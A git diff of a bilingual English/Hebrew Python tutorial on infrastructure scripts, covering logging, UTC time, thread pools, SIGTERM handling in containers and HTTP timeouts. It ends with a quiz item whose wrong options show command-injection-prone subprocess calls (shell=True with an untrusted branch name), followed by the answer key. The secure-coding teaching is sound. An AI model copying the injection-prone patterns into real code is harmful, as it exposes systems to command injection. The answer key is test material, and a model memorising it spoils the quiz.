-<li><strong>Logging rules:</strong> libraries call <code>logging.getLogger(__name__)</code> and never configure handlers; only the entry point configures, once. The dotted name forms a hierarchy (<code>myapp.db</code> propagates to <code>myapp</code> and the root), so you can set <code>logging.getLogger("botocore").setLevel(logging.WARNING)</code> to silence noise. Use lazy formatting <code>log.info("x=%s", x)</code>, not f-strings, so disabled levels cost nothing.</li>
-<li><code>print</code> has no level, no timestamp, no logger name, is block-buffered when stdout is a pipe (set <code>PYTHONUNBUFFERED=1</code> in containers) and can't be filtered. Structured JSON logs are covered in <a href="#/lesson/py-production-services">Python services in production</a>; libraries like structlog or python-json-logger save writing the formatter.</li>
-<li><strong>Config:</strong> <code>tomllib</code> (3.11+) reads TOML, read-only; <code>json.dumps(obj, default=str)</code> serializes datetimes/Decimals lazily but lossy; pick explicit encoders for contracts. Big integers and floats: see <a href="#/lesson/pr-encoding-serialization">encoding and serialization</a>.</li>
-<li><strong>Time:</strong> always <code>datetime.now(timezone.utc)</code>. <code>datetime.utcnow()</code> returns a <em>naive</em> datetime and is deprecated since 3.12. Use <code>zoneinfo.ZoneInfo("Asia/Jerusalem")</code> only for display. <code>datetime.fromisoformat("2026-11-22T10:00:00Z")</code> accepts the <code>Z</code> since 3.11. Details in <a href="#/lesson/pr-time-timestamps">time and timestamps</a>.</li>
-<li>For bigger CLIs, <strong>typer</strong> (type hints become options) or <strong>click</strong>; argparse wins when the script must run with zero dependencies on a bastion.</li>
-</ul>`,
-        he: `<pre>import argparse, logging, json, os, sys, tomllib
+<p>The exit code matters because cron, systemd and Kubernetes decide by it whether the job failed. <code>log.exception</code> writes the message together with the traceback. And <code>--dry-run</code> is a gift to whoever runs the tool for the first time in production.</p>
+<p><strong>Logging</strong> has one main rule: modules and libraries only call <code>logging.getLogger(__name__)</code>, and the entry point alone configures handlers. Logger names form a tree. A message from <code>myapp.db</code> goes up to <code>myapp</code> and then to the root, so you can quiet a noisy library with <code>logging.getLogger("botocore").setLevel(logging.WARNING)</code>. Write <code>log.info("x=%s", x)</code> and not an f-string, so that a disabled level doesn't pay for formatting.</p>
+<p><code>print</code> gives you none of this: no level, no timestamp, no logger name, no filter. When stdout is a pipe it's also buffered in blocks, so lines arrive late (set <code>PYTHONUNBUFFERED=1</code> in containers). Libraries such as structlog and python-json-logger save you from writing the JSON formatter. <a href="#/lesson/py-production-services">Python services in production</a> continues from here.</p>
+<p><strong>Config and JSON:</strong> <code>tomllib</code> (3.11+) reads TOML and doesn't write it. <code>json.dumps(obj, default=str)</code> is a quick way to print datetimes and Decimals, but it loses their type, so use explicit encoders when another system reads the result. For big integers and floats see <a href="#/lesson/pr-encoding-serialization">encoding and serialization</a>.</p>
+<p><strong>Time:</strong> always use <code>datetime.now(timezone.utc)</code>. <code>datetime.utcnow()</code> returns a <em>naive</em> value, with no timezone, and it's deprecated since 3.12. Keep <code>zoneinfo.ZoneInfo("Asia/Jerusalem")</code> for display. Since 3.11, <code>datetime.fromisoformat("2026-11-22T10:00:00Z")</code> accepts the <code>Z</code>. The details are in <a href="#/lesson/pr-time-timestamps">time and timestamps</a>.</p>
+<p>For a bigger CLI look at <strong>typer</strong>, where type hints become options, or <strong>click</strong>. On a bastion with zero dependencies, argparse wins. Our tool now has everything except speed: 200 hosts, one after the other.</p>`,
+        he: `<p>זה שלד שלם שאפשר להעתיק. עקוב אחרי <code>main</code> מלמעלה למטה: היא קוראת את האפשרויות, מגדירה logging פעם אחת, טוענת את ה-config, עובדת, ומחזירה קוד יציאה:</p>
+<pre>import argparse, logging, json, os, sys, tomllib
 from datetime import datetime, timezone, timedelta
 
 log = logging.getLogger(__name__)            # module logger: "myapp.rotate"
@@ -1719,19 +1912,19 @@ def main(argv=None) -&gt; int:
 
 if __name__ == "__main__":
     sys.exit(main())</pre>
-<ul>
-<li><strong>כללי logging:</strong> ספריות קוראות ל-<code>logging.getLogger(__name__)</code> ואף פעם לא מגדירות handlers; רק נקודת הכניסה מגדירה, פעם אחת. השם עם הנקודות יוצר היררכיה (<code>myapp.db</code> מעביר הלאה ל-<code>myapp</code> ול-root), כך שאפשר להריץ <code>logging.getLogger("botocore").setLevel(logging.WARNING)</code> כדי להשתיק רעש. משתמשים בפורמט עצל, <code>log.info("x=%s", x)</code>, ולא ב-f-strings, כדי שרמות כבויות לא יעלו כלום.</li>
-<li>ל-<code>print</code> אין רמה, אין timestamp ואין שם logger, הוא עובר ל-buffering בבלוקים כש-stdout הוא pipe (ב-containers קובעים <code>PYTHONUNBUFFERED=1</code>), ואי אפשר לסנן אותו. לוגים מובנים ב-JSON מכוסים בשיעור על <a href="#/lesson/py-production-services">שירותי Python בפרודקשן</a>; ספריות כמו structlog או python-json-logger חוסכות את כתיבת ה-formatter.</li>
-<li><strong>Config:</strong> <code>tomllib</code> (מגרסה 3.11) קורא TOML, לקריאה בלבד; <code>json.dumps(obj, default=str)</code> מסדר datetimes ו-Decimals בדרך עצלה אבל עם איבוד מידע; לחוזים בחר encoders מפורשים. מספרים גדולים ו-floats: ראה <a href="#/lesson/pr-encoding-serialization">encoding ו-serialization</a>.</li>
-<li><strong>זמן:</strong> תמיד <code>datetime.now(timezone.utc)</code>. <code>datetime.utcnow()</code> מחזיר datetime <em>נאיבי</em> (בלי timezone) והוא deprecated מגרסה 3.12. <code>zoneinfo.ZoneInfo("Asia/Jerusalem")</code> רק לתצוגה. <code>datetime.fromisoformat("2026-11-22T10:00:00Z")</code> מקבל את ה-<code>Z</code> מגרסה 3.11. פרטים בשיעור על <a href="#/lesson/pr-time-timestamps">זמן ו-timestamps</a>.</li>
-<li>ל-CLIs גדולים יותר: <strong>typer</strong> (ה-type hints הופכים לאפשרויות) או <strong>click</strong>; argparse מנצח כשהסקריפט חייב לרוץ בלי שום תלות על bastion.</li>
-</ul>`
+<p>קוד היציאה חשוב כי לפיו cron, systemd ו-Kubernetes מחליטים אם ה-job נכשל. <code>log.exception</code> כותב את ההודעה יחד עם ה-traceback. ו-<code>--dry-run</code> הוא מתנה למי שמריץ את הכלי בפרודקשן בפעם הראשונה.</p>
+<p>ל-<strong>logging</strong> יש כלל אחד עיקרי: מודולים וספריות רק קוראים ל-<code>logging.getLogger(__name__)</code>, ורק נקודת הכניסה מגדירה handlers. שמות ה-loggers יוצרים עץ. הודעה מ-<code>myapp.db</code> עולה ל-<code>myapp</code> ומשם ל-root, ולכן אפשר להשתיק ספרייה רועשת עם <code>logging.getLogger("botocore").setLevel(logging.WARNING)</code>. כתוב <code>log.info("x=%s", x)</code> ולא f-string, כדי שרמה כבויה לא תשלם על הפורמט.</p>
+<p>ל-<code>print</code> אין כלום מזה: אין רמה, אין timestamp, אין שם logger ואין סינון. כש-stdout הוא pipe הוא גם עובר buffering בבלוקים, והשורות מגיעות באיחור (ב-containers קובעים <code>PYTHONUNBUFFERED=1</code>). ספריות כמו structlog או python-json-logger חוסכות לך את כתיבת ה-formatter ל-JSON. השיעור על <a href="#/lesson/py-production-services">שירותי Python בפרודקשן</a> ממשיך מכאן.</p>
+<p><strong>Config ו-JSON:</strong> <code>tomllib</code> (מגרסה 3.11) קורא TOML ולא כותב אותו. <code>json.dumps(obj, default=str)</code> הוא דרך מהירה להדפיס datetimes ו-Decimals, אבל הטיפוס שלהם הולך לאיבוד, ולכן השתמש ב-encoders מפורשים כשמערכת אחרת קוראת את התוצאה. על מספרים גדולים ו-floats קרא בשיעור על <a href="#/lesson/pr-encoding-serialization">encoding ו-serialization</a>.</p>
+<p><strong>זמן:</strong> השתמש תמיד ב-<code>datetime.now(timezone.utc)</code>. הפונקציה <code>datetime.utcnow()</code> מחזירה ערך <em>נאיבי</em>, בלי timezone, והיא deprecated מגרסה 3.12. שמור את <code>zoneinfo.ZoneInfo("Asia/Jerusalem")</code> לתצוגה. מגרסה 3.11, <code>datetime.fromisoformat("2026-11-22T10:00:00Z")</code> מקבל את ה-<code>Z</code>. הפרטים בשיעור על <a href="#/lesson/pr-time-timestamps">זמן ו-timestamps</a>.</p>
+<p>ל-CLI גדול יותר הסתכל על <strong>typer</strong>, שבו ה-type hints הופכים לאפשרויות, או על <strong>click</strong>. על bastion בלי שום תלות, argparse מנצח. לכלי שלנו יש עכשיו הכל חוץ ממהירות: 200 שרתים, אחד אחרי השני.</p>`
       }
     },
     {
-      h: { en: "concurrent.futures: 200 hosts in 20 seconds instead of 10 minutes", he: "concurrent.futures: 200 שרתים ב-20 שניות במקום 10 דקות" },
+      h: { en: "200 hosts in 20 seconds instead of 10 minutes", he: "200 שרתים ב-20 שניות במקום 10 דקות" },
       body: {
-        en: `<p>Checking 200 hosts over SSH or HTTP at 3 s each is 10 minutes sequentially. The work is IO-bound (waiting on the network), so threads parallelize it fine despite the GIL (it is released while blocked on sockets).</p>
+        en: `<p>At 3 seconds per host, 200 hosts take 10 minutes, which is exactly the interval of our cron job. Almost all of that time is spent waiting for the network, so the work is <em>IO-bound</em>. Threads help here even with Python's GIL, the lock that lets one thread at a time run Python code, because a thread releases it while it waits on a socket.</p>
+<p>In the next sample look at two places: the limit on the number of workers, and the line where errors come back:</p>
 <pre>from concurrent.futures import ThreadPoolExecutor, as_completed
 import subprocess
 
@@ -1753,12 +1946,12 @@ with ThreadPoolExecutor(max_workers=32) as pool:       # bounded: don't open 200
             failures[host] = repr(e)
 
 print(f"{len(results)} ok, {len(failures)} failed")</pre>
-<ul>
-<li><code>max_workers</code> is a concurrency limit protecting the targets (SSH <code>MaxStartups</code> defaults to 10:30:100 on the bastion, API rate limits, DB connections).</li>
-<li>Exceptions inside a worker are stored on the future and only raised by <code>.result()</code>. If you never call it, failures vanish silently.</li>
-<li>CPU-bound work (hashing, parsing huge files): <code>ProcessPoolExecutor</code>. Thousands of concurrent HTTP calls: asyncio + httpx/aiohttp (<a href="#/lesson/py-asyncio-deep">asyncio in depth</a>). Threads vs processes vs the GIL: <a href="#/lesson/py-gil-free-threading">GIL and free-threading</a>.</li>
-</ul>`,
-        he: `<p>בדיקה של 200 שרתים ב-SSH או HTTP, 3 שניות כל אחד, לוקחת 10 דקות ברצף. העבודה היא IO-bound (המתנה לרשת), אז threads מקבילים אותה מצוין למרות ה-GIL (הוא משתחרר בזמן חסימה על sockets).</p>
+<p>With 32 workers, 200 hosts at 3 seconds each finish in about 20 seconds. <code>max_workers</code> isn't there for your machine. It protects the targets: SSH's <code>MaxStartups</code> on the bastion (10:30:100 by default), an API rate limit, or the connections of a DB.</p>
+<p>An exception inside a worker doesn't stop anything. It's stored on the future and raised only when you call <code>.result()</code>. If you never call it, the failure disappears without a trace, and a health check that hides failures is worse than none.</p>
+<p>Threads aren't the answer to everything. For CPU-bound work such as hashing or parsing huge files, use <code>ProcessPoolExecutor</code>. For thousands of HTTP calls at once, use asyncio with httpx or aiohttp (<a href="#/lesson/py-asyncio-deep">asyncio in depth</a>). The reasons are in <a href="#/lesson/py-gil-free-threading">GIL and free-threading</a>.</p>
+<p>The script is fast and honest now. If it grows into a service that runs all the time, someone will want to stop it.</p>`,
+        he: `<p>ב-3 שניות לשרת, 200 שרתים לוקחים 10 דקות, בדיוק המרווח של ה-cron job שלנו. כמעט כל הזמן הזה הוא המתנה לרשת, כלומר העבודה היא <em>IO-bound</em>. כאן threads עוזרים גם עם ה-GIL של Python, המנעול שנותן רק ל-thread אחד בכל רגע להריץ קוד Python, כי thread משחרר אותו בזמן שהוא מחכה ל-socket.</p>
+<p>בדוגמה הבאה הסתכל על שני מקומות: ההגבלה על מספר ה-workers, והשורה שבה השגיאות חוזרות:</p>
 <pre>from concurrent.futures import ThreadPoolExecutor, as_completed
 import subprocess
 
@@ -1780,17 +1973,17 @@ with ThreadPoolExecutor(max_workers=32) as pool:       # bounded: don't open 200
             failures[host] = repr(e)
 
 print(f"{len(results)} ok, {len(failures)} failed")</pre>
-<ul>
-<li><code>max_workers</code> הוא הגבלת concurrency שמגינה על היעדים (ה-<code>MaxStartups</code> של SSH הוא 10:30:100 כברירת מחדל ב-bastion, rate limits של APIs, חיבורים ל-DB).</li>
-<li>exceptions בתוך worker נשמרים על ה-future ונזרקים רק ב-<code>.result()</code>. אם אף פעם לא קוראים לו, הכשלונות נעלמים בשקט.</li>
-<li>עבודה CPU-bound (hashing, פענוח קבצים ענקיים): <code>ProcessPoolExecutor</code>. אלפי קריאות HTTP במקביל: asyncio עם httpx או aiohttp (<a href="#/lesson/py-asyncio-deep">asyncio לעומק</a>). threads מול processes מול ה-GIL: <a href="#/lesson/py-gil-free-threading">GIL ו-free-threading</a>.</li>
-</ul>`
+<p>עם 32 workers, 200 שרתים של 3 שניות נגמרים בערך ב-20 שניות. הארגומנט <code>max_workers</code> לא נמצא שם בשביל המכונה שלך. הוא מגן על היעדים: על ה-<code>MaxStartups</code> של SSH ב-bastion (ברירת המחדל היא 10:30:100), על rate limit של API, או על החיבורים של DB.</p>
+<p>exception בתוך worker לא עוצר כלום. הוא נשמר על ה-future, ונזרק רק כשקוראים ל-<code>.result()</code>. אם אף פעם לא קוראים לו, הכישלון נעלם בלי עקבות, ובדיקת בריאות שמסתירה כשלונות גרועה יותר מכלום.</p>
+<p>threads הם לא התשובה לכל דבר. לעבודה שהיא CPU-bound, כמו hashing או פענוח של קבצים ענקיים, השתמש ב-<code>ProcessPoolExecutor</code>. לאלפי קריאות HTTP בבת אחת, השתמש ב-asyncio עם httpx או aiohttp (<a href="#/lesson/py-asyncio-deep">asyncio לעומק</a>). ההסבר נמצא בשיעור על <a href="#/lesson/py-gil-free-threading">ה-GIL ו-free-threading</a>.</p>
+<p>הסקריפט מהיר ואמין עכשיו. אם הוא יגדל לשירות שרץ כל הזמן, מישהו ירצה לעצור אותו.</p>`
       }
     },
     {
-      h: { en: "signal for graceful shutdown, and HTTP: urllib vs requests vs httpx", he: "signal לכיבוי מסודר, ו-HTTP: urllib מול requests מול httpx" },
+      h: { en: "Stopping when asked, and a last word on HTTP", he: "לעצור כשמבקשים, ומילה אחרונה על HTTP" },
       body: {
-        en: `<p>Kubernetes stops a Pod by sending <strong>SIGTERM</strong>, waiting <code>terminationGracePeriodSeconds</code> (default 30 s), then SIGKILL. Python installs a handler only for SIGINT (KeyboardInterrupt), not SIGTERM. Worse: if your process is <strong>PID 1</strong> in the container, the kernel ignores signals that have no handler, so a plain Python worker as PID 1 ignores SIGTERM entirely and every deploy waits 30 s and then gets killed mid-job.</p>
+        en: `<p>Kubernetes stops a Pod by sending <strong>SIGTERM</strong>, waiting <code>terminationGracePeriodSeconds</code> (30 seconds by default), and then sending SIGKILL. Python installs a handler only for SIGINT, the signal of Ctrl+C, and not for SIGTERM.</p>
+<p>In a container it gets worse. Your process is often <strong>PID 1</strong>, and the kernel ignores signals to PID 1 that have no handler. So a plain Python worker doesn't react to SIGTERM at all: every deploy waits 30 seconds and then kills it in the middle of a job. The solution is a handler that does one small thing:</p>
 <pre>import signal, threading
 
 stop = threading.Event()
@@ -1807,10 +2000,9 @@ while not stop.is_set():
     for msg in batch:
         process(msg); msg.ack()
 log.info("drained, exiting")</pre>
-<ul>
-<li>Use exec-form <code>CMD ["python", "-m", "app"]</code>. Shell form (<code>CMD python -m app</code>) makes <code>/bin/sh</code> PID 1, and sh doesn't forward SIGTERM. Or run a tiny init (<code>tini</code>, <code>docker run --init</code>).</li>
-<li>Signal handlers run in the main thread between bytecodes: keep them tiny (set a flag). In asyncio use <code>loop.add_signal_handler</code>.</li>
-</ul>
+<p>The handler only sets a flag. The loop checks the flag between batches, finishes what it holds, and exits. The short <code>wait_seconds=5</code> is part of the design: with a wait of 60 seconds the loop would notice the flag too late.</p>
+<p>Keep handlers that small, because they run in the main thread between bytecode instructions. In asyncio use <code>loop.add_signal_handler</code>. And make sure the signal reaches Python in the first place: write <code>CMD ["python", "-m", "app"]</code>. The shell form, <code>CMD python -m app</code>, makes <code>/bin/sh</code> PID 1, and sh doesn't pass SIGTERM on. A tiny init (<code>tini</code>, <code>docker run --init</code>) also solves it.</p>
+<p>The last drawer is HTTP. Before you choose a client, read the timeout row:</p>
 <table>
 <tr><th></th><th><code>urllib.request</code> (stdlib)</th><th>requests</th><th>httpx</th></tr>
 <tr><td>Install</td><td>Nothing</td><td>pip</td><td>pip</td></tr>
@@ -1819,13 +2011,15 @@ log.info("drained, exiting")</pre>
 <tr><td>Async, HTTP/2</td><td>No</td><td>No</td><td>Yes (<code>AsyncClient</code>, <code>http2=True</code>)</td></tr>
 <tr><td>Use when</td><td>Zero-dependency scripts, health checks</td><td>Sync code, huge ecosystem</td><td>New code, sync or async</td></tr>
 </table>
+<p>Two of the three wait forever by default, which is the bug from the opening in another costume. With the standard library alone, a call looks like this. It gets a token from the EC2 metadata service:</p>
 <pre>import urllib.request, json
 req = urllib.request.Request("http://169.254.169.254/latest/api/token", method="PUT",
                              headers={"X-aws-ec2-metadata-token-ttl-seconds": "300"})
 with urllib.request.urlopen(req, timeout=2) as r:      # ALWAYS pass timeout
     token = r.read().decode()</pre>
-<p>Retries, pooling and timeouts for real API clients (boto3, httpx, the Kubernetes client) are in <a href="#/lesson/python-infra-toolbox">the Python infra toolbox</a>.</p>`,
-        he: `<p>Kubernetes עוצר Pod על ידי שליחת <strong>SIGTERM</strong>, המתנה של <code>terminationGracePeriodSeconds</code> (ברירת מחדל 30 שניות), ואז SIGKILL. Python מתקין handler רק ל-SIGINT (KeyboardInterrupt), לא ל-SIGTERM. גרוע מזה: אם ה-process שלך הוא <strong>PID 1</strong> ב-container, ה-kernel מתעלם מסיגנלים שאין להם handler, אז worker פשוט של Python שרץ כ-PID 1 מתעלם מ-SIGTERM לגמרי, וכל deploy מחכה 30 שניות ואז הורג אותו באמצע עבודה.</p>
+<p>Now you can fix the script on the bastion with no <code>pip install</code>: a list of arguments with a <code>timeout</code>, a pool of 32 threads that reports its failures, JSON logs with a UTC time, and an exit code. If you remember one thing, let it be this: anything that waits needs a timeout. When you do have a network and need retries and pooling for boto3, httpx or the Kubernetes client, continue to <a href="#/lesson/python-infra-toolbox">the Python infra toolbox</a>.</p>`,
+        he: `<p>Kubernetes עוצר Pod כך: הוא שולח <strong>SIGTERM</strong>, מחכה <code>terminationGracePeriodSeconds</code> (ברירת המחדל היא 30 שניות), ואז שולח SIGKILL. Python מתקין handler רק ל-SIGINT, הסיגנל של Ctrl+C, ולא ל-SIGTERM.</p>
+<p>ב-container זה גרוע יותר. ה-process שלך הוא לעתים קרובות <strong>PID 1</strong>, וה-kernel מתעלם מסיגנלים ל-PID 1 שאין להם handler. לכן worker פשוט של Python לא מגיב ל-SIGTERM בכלל: כל deploy מחכה 30 שניות, ואז הורג אותו באמצע עבודה. הפתרון הוא handler שעושה דבר קטן אחד:</p>
 <pre>import signal, threading
 
 stop = threading.Event()
@@ -1842,10 +2036,9 @@ while not stop.is_set():
     for msg in batch:
         process(msg); msg.ack()
 log.info("drained, exiting")</pre>
-<ul>
-<li>השתמש בצורת exec: <code>CMD ["python", "-m", "app"]</code>. צורת shell (<code>CMD python -m app</code>) הופכת את <code>/bin/sh</code> ל-PID 1, ו-sh לא מעביר את ה-SIGTERM הלאה. אפשר גם להריץ init קטן (<code>tini</code>, <code>docker run --init</code>).</li>
-<li>signal handlers רצים ב-thread הראשי בין פקודות bytecode: שמור אותם קטנים (רק להדליק דגל). ב-asyncio משתמשים ב-<code>loop.add_signal_handler</code>.</li>
-</ul>
+<p>ה-handler רק מדליק דגל. הלולאה בודקת את הדגל בין batches, מסיימת את מה שבידיים שלה ויוצאת. ההמתנה הקצרה, <code>wait_seconds=5</code>, היא חלק מהתכנון: עם המתנה של 60 שניות הלולאה הייתה רואה את הדגל מאוחר מדי.</p>
+<p>שמור על handlers קטנים כאלה, כי הם רצים ב-thread הראשי בין פקודות bytecode. ב-asyncio משתמשים ב-<code>loop.add_signal_handler</code>. וודא שהסיגנל בכלל מגיע ל-Python: כתוב <code>CMD ["python", "-m", "app"]</code>. צורת ה-shell, <code>CMD python -m app</code>, הופכת את <code>/bin/sh</code> ל-PID 1, ו-sh לא מעביר את SIGTERM הלאה. גם init קטן (<code>tini</code>, <code>docker run --init</code>) פותר את זה.</p>
+<p>המגירה האחרונה היא HTTP. לפני שאתה בוחר client, קרא את השורה על timeout:</p>
 <table>
 <tr><th></th><th><code>urllib.request</code> (stdlib)</th><th>requests</th><th>httpx</th></tr>
 <tr><td>התקנה</td><td>כלום</td><td>pip</td><td>pip</td></tr>
@@ -1854,12 +2047,13 @@ log.info("drained, exiting")</pre>
 <tr><td>Async, HTTP/2</td><td>לא</td><td>לא</td><td>כן (<code>AsyncClient</code>, <code>http2=True</code>)</td></tr>
 <tr><td>מתי</td><td>סקריפטים בלי תלויות, health checks</td><td>קוד סינכרוני, אקוסיסטם ענק</td><td>קוד חדש, סינכרוני או async</td></tr>
 </table>
+<p>שניים מהשלושה מחכים לנצח כברירת מחדל, וזה הבאג מהפתיחה בתחפושת אחרת. עם הספרייה הסטנדרטית בלבד, קריאה נראית כך. היא מביאה token משירות ה-metadata של EC2:</p>
 <pre>import urllib.request, json
 req = urllib.request.Request("http://169.254.169.254/latest/api/token", method="PUT",
                              headers={"X-aws-ec2-metadata-token-ttl-seconds": "300"})
 with urllib.request.urlopen(req, timeout=2) as r:      # ALWAYS pass timeout
     token = r.read().decode()</pre>
-<p>Retries, pooling ו-timeouts ל-clients אמיתיים של APIs (boto3, httpx, ה-client של Kubernetes) נמצאים ב<a href="#/lesson/python-infra-toolbox">ארגז הכלים של Python לתשתיות</a>.</p>`
+<p>עכשיו אתה יכול לתקן את הסקריפט על ה-bastion בלי <code>pip install</code>: list של ארגומנטים עם <code>timeout</code>, מאגר של 32 threads שמדווח על הכשלונות שלו, לוגים ב-JSON עם זמן ב-UTC, וקוד יציאה. אם תזכור דבר אחד, שיהיה זה: לכל דבר שמחכה צריך timeout. כשיש לך רשת, ואתה צריך retries ו-pooling בשביל boto3, httpx או ה-client של Kubernetes, המשך לשיעור על <a href="#/lesson/python-infra-toolbox">ארגז הכלים של Python לתשתיות</a>.</p>`
       }
     }
   ],
@@ -1893,7 +2087,7 @@ with urllib.request.urlopen(req, timeout=2) as r:      # ALWAYS pass timeout
   quiz: [
     {
       q: { en: "Which subprocess call is safe when 'branch' comes from a web request?", he: "איזו קריאה ל-subprocess בטוחה כש-'branch' מגיע מבקשת web?" },
-      options: [ { en: "subprocess.run(f\"git checkout {branch}\", shell=True)", he: "subprocess.run(f\"git checkout {branch}\", shell=True)" }, { en: "os.system(\"git checkout \" + branch)", he: "os.system(\"git checkout \" + branch)" }, { en: "subprocess.run([\"git\", \"checkout\", \"--\", branch], check=True)", he: "subprocess.run([\"git\", \"checkout\", \"--\", branch], check=True)" }, { en: "subprocess.run(\"git checkout \" + branch.strip(), shell=True)", he: "subprocess.run(\"git checkout \" + branch.strip(), shell=True)" } ],
+      options: [ { en: "subprocess.run(f\"git checkout {branch}\", shell=True)", he: "subprocess.run(f\"git checkout {branch}\", shell=True)" }, { en: "os.system(\"git checkout \" + branch)", he: "os.system(\"git checkout \" + branch)" }, { en: "subprocess.run([\"git\", \"switch\", \"--\", branch], check=True)", he: "subprocess.run([\"git\", \"switch\", \"--\", branch], check=True)" }, { en: "subprocess.run(\"git checkout \" + branch.strip(), shell=True)", he: "subprocess.run(\"git checkout \" + branch.strip(), shell=True)" } ],
       answer: 2,
       explain: { en: "With a list there is no shell, so ';', '|' or '$( )' in the value are just characters in one argument. The '--' also stops a value like '-f' from being read as an option.", he: "עם list אין shell, אז ';', '|' או '$( )' בערך הם סתם תווים בארגומנט אחד. ה-'--' גם מונע מערך כמו '-f' להתפרש כאפשרות." }
     },
